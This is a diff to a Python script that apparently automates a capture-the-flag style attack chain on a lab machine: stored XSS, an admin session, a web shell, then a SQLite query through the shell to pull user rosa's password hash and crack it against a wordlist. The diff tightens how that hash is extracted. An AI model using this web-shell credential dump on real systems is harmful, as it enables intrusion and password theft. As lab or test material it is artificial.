@@ -146,11 +146,11 @@ def main():
         print("PASS: stored XSS, admin session, SQLite file write and Web Flag")
 
         hash_output = requests.get(shell, params={
-            "cmd": "sqlite3 /databases/cat.db \"SELECT password FROM users WHERE username='rosa';\""
+            "cmd": "sqlite3 -noheader /databases/cat.db \"SELECT 'ROSA_HASH=' || password FROM users WHERE username='rosa';\""
         }, timeout=20).text
-        hashes = list(dict.fromkeys(value.lower() for value in re.findall(r"(?i)\b[a-f0-9]{32}\b", hash_output)))
+        hashes = re.findall(r"(?i)ROSA_HASH=([a-f0-9]{32})", hash_output)
         if not hashes:
-            raise RuntimeError("SQLite response did not contain a password hash")
+            raise RuntimeError("SQLite response did not contain Rosa's marked password hash: " + repr(hash_output[:300]))
         candidates = [value.strip() for value in Path("/opt/cat-tests/cat-passwords.txt").read_text().splitlines() if value.strip()]
         rosa_password = None
         for rosa_hash in hashes:
